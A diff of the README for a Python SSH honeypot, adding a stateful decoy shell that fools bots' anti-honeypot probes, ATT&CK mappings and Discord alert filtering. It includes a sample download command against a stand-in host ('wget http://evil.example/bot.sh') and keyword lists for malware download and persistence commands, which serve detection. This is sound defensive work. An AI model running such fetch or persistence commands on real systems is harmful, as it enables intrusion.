@@ -6,14 +6,15 @@ A medium-interaction Python SSH honeypot built with `paramiko` that captures bru
 
 ## Features
 
-- **Fake SSH Server (`honeypot.py`)**: Impersonates an Ubuntu 22.04 OpenSSH server (`SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.1`), logs every login attempt, and accepts credentials to trap attackers in a decoy shell (supports both interactive PTY sessions and single-command `exec` requests).
-- **Interactive Decoy Shell (`shell.py`)**: Emulates a realistic Linux server (`prod-web-01`) with responses for recon, network, process, and filesystem commands, decoy files (`notes.txt`, `deploy.sh`, `/etc/passwd`, `/etc/shadow`, `.bash_history`), chained commands (`;`, `&&`), `sudo`, and download traps (`wget`, `curl`, `tftp`, `scp`).
+- **Realistic SSH Server (`honeypot.py`)**: Impersonates an Ubuntu 22.04 OpenSSH server (`SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.1`), defeats accept-all honeypot checks by rejecting the 1st login attempt and accepting on the 2nd (logging every attempt with `accepted: true/false`), and handles both interactive PTY sessions and sequential non-interactive `exec` channels through the stateful fake shell.
+- **Anti-Honeypot Stateful Decoy Shell (`shell.py`)**: Per-connection `FakeShellSession` emulating `prod-web-01` that safely passes automated bot evasion probes without `subprocess` or `eval()`:
+  - Random session PID (`$$`), positional parameters (`set --`, `$#`, `$1`, `$2`), and inline bash functions (`f_name() { ... }; f_name 'arg'`).
+  - `sh -c '...'` unwrapping, POSIX `printf` format strings, bash-quoted `echo` (`shlex.split`), quote/brace-aware chained commands (`;`, `&&`), and safe `ast`-based integer arithmetic (`$((...))`).
+  - Realistic Linux recon outputs (`whoami`, `uname -a`, `ls -la`, `ifconfig`, `ps aux`, `cat /etc/passwd`, `cat /etc/shadow`, decoy `notes.txt` & `deploy.sh`) and download traps (`wget`, `curl`, `tftp`, `scp`).
 - **Structured JSONL Logging (`logger.py`)**: Thread-safe, UTC-timestamped event logging to `events.jsonl` for SIEM ingestion and downstream analytics.
-- **Real-Time Threat Enrichment & Alerting (`enricher.py`)**:
-  - Tails `events.jsonl` live and skips non-actionable TCP open/close noise.
-  - Queries **AbuseIPDB** (with in-memory IP caching and private-IP filtering) for abuse confidence score, country, ISP, and report count.
-  - Maps observed events to **MITRE ATT&CK** technique IDs.
-  - Saves enriched records to `enriched_events.jsonl` and pushes real-time alerts to a **Discord Webhook**.
+- **Real-Time Threat Enrichment & Smart Discord Alerting (`enricher.py`)**:
+  - Tails `events.jsonl` live, enriches every target event via **AbuseIPDB** (thread-safe in-memory IP caching + private-IP filtering), maps to **MITRE ATT&CK** (including `T1497` anti-honeypot evasion), and persists **all** events to `enriched_events.jsonl`.
+  - Reduces Discord webhook spam by suppressing failed logins and repetitive `check_...` anti-honeypot probes, sending immediate high-priority alerts for successful logins, Stage 2 download/execution (`wget`, `curl`, `chmod`, `tftp`, `scp`, `base64`, `python`, `perl`), persistence (`crontab`, `.ssh/authorized_keys`, `useradd`), and unrecognized non-probe commands, with a thread-safe per-IP 60-second cooldown.
 - **Automated Threat Reporting (`analyze.py`)**: Aggregates `enriched_events.jsonl` into `reports/THREAT_REPORT.md` with `matplotlib` bar charts for top attacker countries, attempted passwords, and MITRE ATT&CK techniques.
 
 ---
@@ -45,10 +46,10 @@ Attacker (SSH / Port 22 -> 2222)
 
 ```text
 SSH-honeypot/
-├── honeypot.py                  # Core Paramiko SSH server (listens on 0.0.0.0:2222)
-├── shell.py                     # Medium-interaction fake Ubuntu shell & command handlers
+├── honeypot.py                  # Paramiko SSH server (2-attempt auth, PTY & multi-exec channels)
+├── shell.py                     # Stateful FakeShellSession (anti-honeypot trap & decoy Linux shell)
 ├── logger.py                    # Thread-safe JSONL event logger (writes events.jsonl)
-├── enricher.py                  # Real-time AbuseIPDB enricher, MITRE mapper & Discord alerter
+├── enricher.py                  # AbuseIPDB enricher, MITRE ATT&CK mapper & anti-spam Discord alerter
 ├── analyze.py                   # SOC analytics & Markdown/chart threat report generator
 ├── requirements.txt             # Python dependencies
 ├── .gitignore                   # Excludes .env, venv/, RSA keys, and __pycache__/
@@ -74,7 +75,10 @@ SSH-honeypot/
 | :--- | :--- | :--- |
 | `T1110` | Brute Force | SSH password login attempts |
 | `T1059.004` | Unix Shell | Interactive & `exec` shell commands |
+| `T1059.006` | Python | `python`, `python3` execution |
+| `T1497` | Virtualization/Sandbox Evasion | Anti-honeypot probes (`$((`, `$$`, `set --`, `() {`, `sh -c`) |
 | `T1105` | Ingress Tool Transfer | `wget`, `curl`, `tftp`, `scp` |
+| `T1027` | Obfuscated Files or Information | `base64` decoding/execution |
 | `T1082` | System Information Discovery | `uname`, `lscpu`, `nproc`, `uptime`, `hostname`, `arch`, `free`, `df`, `env`, `/proc/`, `/etc/os-release` |
 | `T1087` | Account Discovery | `whoami`, `id`, `groups`, `who`, `w`, `last`, `/etc/passwd`, `/etc/group` |
 | `T1003.008` | OS Credential Dumping (`/etc/shadow`) | Reading `/etc/shadow` |
@@ -131,6 +135,7 @@ SSH_BANNER=SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.1
 LOG_FILE=events.jsonl
 ABUSEIPDB_API_KEY=your_abuseipdb_api_key
 DISCORD_WEBHOOK_URL=your_discord_webhook_url
+ALERT_COOLDOWN_SECONDS=60
 ```
 
 > **Note:** Never commit `.env` or `server.key` to Git. Both are excluded in `.gitignore`.
@@ -159,7 +164,7 @@ Test it from a third terminal:
 ssh root@127.0.0.1 -p 2222
 ```
 
-Enter any password and try commands like `whoami`, `uname -a`, `ls -la`, `cat notes.txt`, `ifconfig`, or `wget http://evil.example/bot.sh`.
+Enter a password twice — the **1st attempt is rejected** (to bypass bot accept-all honeypot checks) and the **2nd attempt logs you in**. Then try commands like `whoami`, `uname -a`, `ls -la`, `cat notes.txt`, `ifconfig`, `sh -c 'printf "\n%s|%s\n" "$((10+32))" "$$"'`, or `wget http://evil.example/bot.sh`.
 
 ### Generate the Threat Intelligence Report
 
